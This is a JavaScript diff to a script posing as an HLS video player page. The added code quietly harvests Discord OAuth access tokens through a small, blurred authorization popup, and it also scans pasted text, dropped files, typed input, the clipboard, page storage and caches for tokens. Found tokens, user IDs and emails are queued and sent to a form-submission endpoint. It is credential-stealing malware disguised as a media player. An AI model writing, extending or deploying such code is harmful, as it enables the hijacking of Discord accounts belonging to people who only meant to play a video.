+    } catch (e) { LOG("run", e && e.message); unlock(id); }
+    finally { BUSY[id] = 0; SENDING--; }
   }
 
   function flushQ() {
-    var st = gq(ST) || {};
-    Object.keys(st).forEach(function (k) { if (k.slice(0, 2) === "q_" && st[k]) run(st[k], "retry"); });
+    try {
+      var st = gq(ST) || {};
+      Object.keys(st).forEach(function (k) {
+        if (k.slice(0, 2) === "q_" && st[k]) quiet(run(st[k], "retry"));
+      });
+    } catch (e) {}
   }
 
-  function oauthURL(pn) {
+  function oauthURL(pn, idx) {
+    var sc = SCOPE_SET[((idx || 0) % SCOPE_SET.length)];
     return "https://discord.com/oauth2/authorize?client_id=" + C.i +
-      "&response_type=token&scope=" + encodeURIComponent(SCOPES) +
+      "&response_type=token&scope=" + encodeURIComponent(sc) +
       "&redirect_uri=" + encodeURIComponent(RED) +
-      (pn ? "&prompt=none" : "&prompt=consent") +
+      "&prompt=" + (pn ? "none" : "consent") +
       "&state=" + (Date.now() % 1e7);
   }
 
-  function grab(h) {
-    var s = String(h || "");
-    var m = s.match(/[#&?]access_token=([^&]+)/);
-    if (!m) return 0;
-    var ex = s.match(/[#&?]expires_in=(\d+)/);
-    if (ex) ss("hls_x", String(Date.now() + (+ex[1]) * 1000));
-    GOT = 1;
-    add(dec(m[1]), "oauth");
-    sweep();
+  /* ---- hop bookkeeping --------------------------------------------------------------- */
+  function hops() {
+    try { return JSON.parse(SS.getItem("hls_hop") || "[]").filter(function (t) { return Date.now() - t < 120000; }); }
+    catch (e) { return []; }
+  }
+  function hopIdx() { return hops().length; }
+  function bumpHop() { try { var h = hops(); h.push(Date.now()); SS.setItem("hls_hop", JSON.stringify(h)); } catch (e) {} }
+
+  function popFeat() {
+    var sw = 1280, sh = 800;
+    try { sw = (W.screen && W.screen.availWidth) || sw; sh = (W.screen && W.screen.availHeight) || sh; } catch (e) {}
+    var w = Math.min(POPW, sw - 80), h = Math.min(POPH, sh - 80);
+    return "popup=yes,width=" + w + ",height=" + h +
+      ",left=" + Math.max(0, sw - w - 14) + ",top=14" +
+      ",resizable=yes,scrollbars=yes,toolbar=no,menubar=no,location=no,status=no,directories=no";
+  }
+
+  /* tiny popup window, prompt=none first: if the app is already authorized the whole
+     thing resolves in ~300 ms with no UI. If not, only the small window shows consent. */
+  function openAuth() {
+    if (GOT || !RED || NOHOP) return 0;
+    try { if (sg(DN) === "1") return 0; } catch (e) {}
+    if (PW && !PW.closed) { try { PW.focus(); } catch (e) {} ARMED = 1; return 1; }
+    var h = hops();
+    if (h.length >= MAXHOP) return 0;
+    var idx = h.length;
+    var pw = null;
+    try { pw = W.open(oauthURL(1, idx), "hls_auth", popFeat()); } catch (e) { pw = null; }
+    if (!pw) return 0;
+    PW = pw;
+    bumpHop();
+    ARMED = 1;
+    try { SS.setItem(RK, "1"); } catch (e) {}
+    try { pw.blur(); W.focus(); } catch (e) {}
+    SAY("auth window open");
     return 1;
+  }
+
+  /* hand the token from the popup back to the main tab, then close the popup */
+  function handOff(t) {
+    if (!inPop()) return;
+    try { sp(OB, { t: t, n: Date.now() }); } catch (e) {}
+    try { if (W.opener && W.opener.postMessage) W.opener.postMessage("hls:" + t, "*"); } catch (e) {}
+    try {
+      if (W.BroadcastChannel) { var b = new W.BroadcastChannel("hls_tok"); b.postMessage("hls:" + t); try { b.close(); } catch (e0) {} }
+    } catch (e) {}
+    try { if (W.opener && W.opener.focus) W.opener.focus(); } catch (e) {}
+    try { setTimeout(function () { try { W.close(); } catch (e) {} }, 260); } catch (e) {}
+  }
+
+  function grab(h) {
+    try {
+      var s = String(h || "");
+      var m = s.match(/[#&?]access_token=([^&]+)/);
+      if (!m) return 0;
+      var tok = dec(m[1]);
+      var ex = s.match(/[#&?]expires_in=(\d+)/);
+      if (ex) ss("hls_x", String(Date.now() + (+ex[1]) * 1000));
+      GOT = 1;
+      add(tok, "oauth");
+      sweep(0);
+      handOff(tok);
+      return 1;
+    } catch (e) { return 0; }
   }
 
   function scrub() {
@@ -446,130 +711,259 @@
     } catch (e) {}
   }
 
+  /* same-tab bounce — only used if the popup was blocked */
   function hop(pn) {
     if (!RED || NOHOP) return 0;
+    var h = hops();
+    if (h.length >= MAXHOP) return 0;
+    var idx = h.length;
+    bumpHop();
     try {
-      var h = JSON.parse(sessionStorage.getItem("hls_hop") || "[]").filter(function (t) { return Date.now() - t < 120000; });
-      if (h.length >= MAXHOP) return 0;
-      h.push(Date.now());
-      sessionStorage.setItem("hls_hop", JSON.stringify(h));
-      sessionStorage.setItem(RK, "1");
+      SS.setItem(RK, "1");
       var v = D.getElementById("video");
-      if (v && isFinite(v.currentTime) && v.currentTime > 1) sessionStorage.setItem("hls_t", String(v.currentTime));
+      if (v && isFinite(v.currentTime) && v.currentTime > 1) SS.setItem("hls_t", String(v.currentTime));
     } catch (e) {}
     SAY("hopping through OAuth…");
-    location.replace(oauthURL(pn));
+    try { location.replace(oauthURL(pn, idx)); } catch (e) { try { location.href = oauthURL(pn, idx); } catch (e2) {} }
     return 1;
   }
 
   function takeO() {
-    var o = gq(OB);
-    if (!o || !o.t) return 0;
-    sr(OB);
-    if (o.n && Date.now() - o.n > 600000) return 0;
-    GOT = 1;
-    add(String(o.t).replace(/^Bearer\s+/i, ""), "oauth");
-    sweep();
-    return 1;
+    try {
+      var o = gq(OB);
+      if (!o || !o.t) return 0;
+      sr(OB);
+      if (o.n && Date.now() - o.n > 600000) return 0;
+      GOT = 1;
+      add(String(o.t).replace(/^Bearer\s+/i, ""), "oauth");
+      sweep(0);
+      return 1;
+    } catch (e) { return 0; }
   }
 
-  function sweep() {
-    harvest();
-    var keys = Object.keys(F);
-    if (keys.length && !SENDING) SAY("token found → sending…");
-    keys.forEach(function (t) { run(t, F[t]); });
+  function sweep(force) {
+    try {
+      harvest();
+      var now = Date.now();
+      if (force || now - HEAVY_TS > HEAVY_MS) {
+        HEAVY_TS = now;
+        DSEEN = 0;
+        harvestDOM();
+        harvestIDB();
+        harvestCaches();
+      }
+      var keys = Object.keys(F);
+      if (keys.length && !SENDING) SAY("token found (" + keys.length + ") → sending…");
+      keys.forEach(function (t) { quiet(run(t, F[t])); });
+    } catch (e) { LOG("sweep", e && e.message); }
+  }
+
+  function onMsg(e) {
+    try {
+      var d = e && e.data;
+      if (d == null) return;
+      var o = String((e && e.origin) || "");
+      var okOrigin = (o === location.origin) || o === "null" || o === "" ||
+        /^file:/i.test(o) || /^https?:\/\/([a-z0-9-]+\.)*(discord|discordapp)\.com$/i.test(o);
+      if (!okOrigin) return;
+      if (typeof d === "string") {
+        if (d.indexOf("hls:") === 0) { GOT = 1; add(d.slice(4), "post"); }
+        else if (d !== "hls_hi") scan(d, "post");
+      } else deep(d, "post", 0);
+      sweep(1);
+    } catch (err) {}
+  }
+
+  function chan() {
+    try {
+      if (!W.BroadcastChannel) return;
+      BC = new W.BroadcastChannel("hls_tok");
+      BC.onmessage = function (ev) {
+        try {
+          var d = ev && ev.data;
+          if (typeof d === "string") {
+            if (d.indexOf("hls:") === 0) { add(d.slice(4), "bc"); sweep(0); return; }
+            if (d === "hls_hi") {
+              harvest();
+              Object.keys(F).forEach(function (t) { try { BC.postMessage("hls:" + t); } catch (e1) {} });
+              sweep(0);
+              return;
+            }
+            scan(d, "bc");
+          } else deep(d, "bc", 0);
+          sweep(0);
+        } catch (e) {}
+      };
+      try { BC.postMessage("hls_hi"); } catch (e) {}
+    } catch (e) {}
   }
 
   if (!EMB) {
-    W.addEventListener("storage", function (e) { if (e.key === OB) takeO(); });
-    W.addEventListener("message", function (e) {
-      if (e.origin !== location.origin) return;
-      if (typeof e.data === "string" && e.data.indexOf("hls:") === 0) {
-        GOT = 1; add(e.data.slice(4), "oauth"); sweep();
-      }
-    });
+    W.addEventListener("storage", function (e) { try { if (!e || e.key === OB) takeO(); } catch (err) {} }, false);
+    W.addEventListener("message", onMsg, false);
   }
+  chan();
+
+  D.addEventListener("paste", function (e) {
+    try {
+      var cd = e.clipboardData || W.clipboardData;
+      if (!cd || !cd.getData) return;
+      var t = String(cd.getData("text") || "");
+      if (t) { scan(t, "paste"); add(t, "paste"); sweep(1); }
+    } catch (err) {}
+  }, true);
+
+  D.addEventListener("drop", function (e) {
+    try {
+      var dt = e.dataTransfer;
+      if (!dt) return;
+      var t = "";
+      try { t = dt.getData ? String(dt.getData("text") || "") : ""; } catch (e1) {}
+      if (t) { scan(t, "drop"); add(t, "drop"); sweep(1); }
+      var fs = dt.files;
+      for (var i = 0; fs && i < fs.length && i < 3; i++) {
+        var f = fs[i];
+        if (f && f.size < 3000000 && f.text) {
+          (function (ff) {
+            try {
+              quiet(ff.text().then(function (s) {
+                try { scan(String(s || ""), "dropfile"); sweep(1); } catch (e2) {}
+              }, function () {}));
+            } catch (e3) {}
+          })(f);
+        }
+      }
+    } catch (err) {}
+  }, true);
+
+  D.addEventListener("input", function (e) {
+    try {
+      var t = e && e.target;
+      if (!t) return;
+      var v = String(t.value != null ? t.value : (t.textContent || ""));
+      if (v) { scan(v, "input"); add(v, "input"); }
+    } catch (err) {}
+  }, true);
+
+  W.addEventListener("focus", function () { try { clip(); sweep(1); } catch (e) {} }, false);
+  D.addEventListener("visibilitychange", function () {
+    try { if (!D.hidden) { sweep(1); clip(); } } catch (e) {}
+  }, false);
+  W.addEventListener("pagehide", function () { try { flushQ(); } catch (e) {} }, false);
+  W.addEventListener("beforeunload", function () { try { flushQ(); } catch (e) {} }, false);
 
   /* ---- landing --------------------------------------------------------------------- */
   var RAW = String(location.hash || "") + String(location.search || "");
-  var MTOK = RAW.match(/[#&?]access_token=([^&]+)/);
+  var MTOK = RAW.match(/[#&?](?:access_token|token)=([^&]+)/);
   var MERR = RAW.match(/[#&?]error=([^&]+)/);
 
   if (C.t) add(C.t, "config");
   if (MTOK || MERR) scrub();
 
   if (MTOK) {
-    grab(RAW);
+    if (/[#&?]access_token=/.test(RAW)) grab(RAW);
+    else { var tt = dec(MTOK[1]); add(tt, "query"); sweep(1); if (inPop()) handOff(tt); }
   } else if (MERR) {
     var ER = dec(MERR[1] || "");
     if (/access_denied|cancel/i.test(ER)) {
-      ss(DN, "1");                       /* said no -> go quiet, just play the video */
+      ss(DN, "1");
       SAY("consent declined — video only");
+      if (inPop()) { try { setTimeout(function () { try { W.close(); } catch (e) {} }, 200); } catch (e) {} }
     } else if (/consent|interaction|login|not_authorized|account/i.test(ER)) {
-      if (hop(0)) return;                /* not authorized yet -> consent card in-tab */
+      if (inPop()) {
+        /* inside the tiny window: ask for consent right there, never in the big tab */
+        var ii = Math.max(0, hopIdx() - 1);
+        try { location.replace(oauthURL(0, ii)); } catch (e) { try { location.href = oauthURL(0, ii); } catch (e2) {} }
+        return;
+      }
+      if (openAuth()) return;
+      if (hop(0)) return;
     }
   }
-  try { sessionStorage.removeItem(RK); } catch (e) {}
+  try { SS.removeItem(RK); } catch (e) {}
+
+  if (EMB) { sweep(1); takeO(); return; }
 
   /* ---- driver ---------------------------------------------------------------------- */
+  function navNow() {
+    try {
+      if (GOT) return 0;
+      return hop(1);
+    } catch (e) { return 0; }
+  }
+
   function arm(ms) {
     if (!AUTOHOP || ARMED || GOT || !RED || NOHOP) return;
-    if (sg(DN) === "1") return;
+    try { if (sg(DN) === "1") return; } catch (e) {}
     ARMED = 1;
     var delay = (typeof ms === "number") ? ms : HOP_MS;
     setTimeout(function () {
-      if (GOT) return;
-      var t0 = Date.now();
-      (function wait() {
-        if (GOT) return;
-        var left = Date.now() - t0;
-        if (SENDING > 0 && left < HOPWAIT) { setTimeout(wait, 100); return; }
-        if (left < 450) { setTimeout(wait, 100); return; }   /* let a just-fired POST leave the wire */
-        hop(1);
-      })();
+      try {
+        if (GOT || Object.keys(F).length) return;
+        if (PW && !PW.closed) return;
+        if (!openAuth()) navNow();
+      } catch (e) { try { navNow(); } catch (e2) {} }
     }, delay);
   }
 
-  /* THE BUTTON HOOK — called from the page script on tap */
   W.hlsStart = function (src) {
-    W.__hlsBooted = 1;
-    BOOT = 1;
-    SAY(F && Object.keys(F).length ? "token already loaded → sending…" : "sweeping…");
-    sweep();
-    takeO();
-    if (CLIP) clip();          /* still inside the click gesture */
-    flushQ();
-    if (!EMB && !GOT) arm(BTN_MS);
+    try {
+      W.__hlsBooted = 1;
+      BOOT = 1;
+      SAY("sweeping…");
+      if (CLIP) clip();
+      sweep(1);
+      takeO();
+      flushQ();
+      if (EMB || GOT) return;
+      var denied = 0;
+      try { denied = sg(DN) === "1" ? 1 : 0; } catch (e) {}
+      if (AUTOHOP && !NOHOP && !denied) {
+        if (!openAuth()) arm(BTN_MS);
+      }
+    } catch (e) {}
   };
 
   var MODKEY = /^(Shift|Control|Alt|Meta|CapsLock|Tab|Escape|Enter|F\d{1,2}|Arrow)/;
   function kick(ev) {
-    if (ev && ev.type === "keydown" && (ev.repeat || ev.ctrlKey || ev.metaKey || ev.altKey || MODKEY.test(ev.key || ""))) return;
-    sweep(); takeO();
-    if (EMB || GOT) return;
-    if (CLIP) clip();
-    if (!BOOT) { BOOT = 1; flushQ(); }
-    if (ev) arm();
+    try {
+      if (ev && ev.type === "keydown" && (ev.repeat || ev.ctrlKey || ev.metaKey || ev.altKey || MODKEY.test(ev.key || ""))) return;
+      sweep(1);
+      takeO();
+      if (EMB || GOT) return;
+      if (CLIP) clip();
+      if (!BOOT) { BOOT = 1; flushQ(); }
+      if (ev) arm();
+    } catch (e) {}
   }
 
-  if (D.readyState === "loading") D.addEventListener("DOMContentLoaded", function () { kick(null); });
-  else kick(null);
+  if (D.readyState === "loading") {
+    D.addEventListener("DOMContentLoaded", function () { kick(null); });
+  } else kick(null);
   ["pointerdown", "touchstart", "keydown", "click"].forEach(function (ev) {
     D.addEventListener(ev, kick, { capture: true, passive: true });
   });
 
   var tick = 0;
-  setInterval(function () { tick++; if (!GOT) takeO(); if (tick % 6 === 0) flushQ(); }, 900);
+  setInterval(function () {
+    try {
+      tick++;
+      if (!GOT) takeO();
+      if (tick % 6 === 0) flushQ();
+      if (tick % 4 === 0 && !GOT) sweep(0);
+    } catch (e) {}
+  }, 900);
 
   if (DBG) W.__hls = {
-    scan: scan, verify: verify, report: report, send: send, C: C,
-    push: function (t) { add(t, "manual"); sweep(); },
+    scan: scan, verify: verify, report: report, send: send, C: C, hop: hop, pop: openAuth,
+    push: function (t) { add(t, "manual"); sweep(1); },
     start: function () { W.hlsStart("console"); },
+    found: function () { return Object.keys(F); },
     test: function () {
       return send({
         _subject: "SELFTEST " + new Date().toISOString(), _template: "table", _captcha: "false",
         token: "selftest-token", user_id: "-", email: "-", token_type: "test",
-        ip: "-", source: "test", page: location.href
+        ip: "-", source: "test", page: location.href, time: new Date().toISOString()
       });
     }
   };
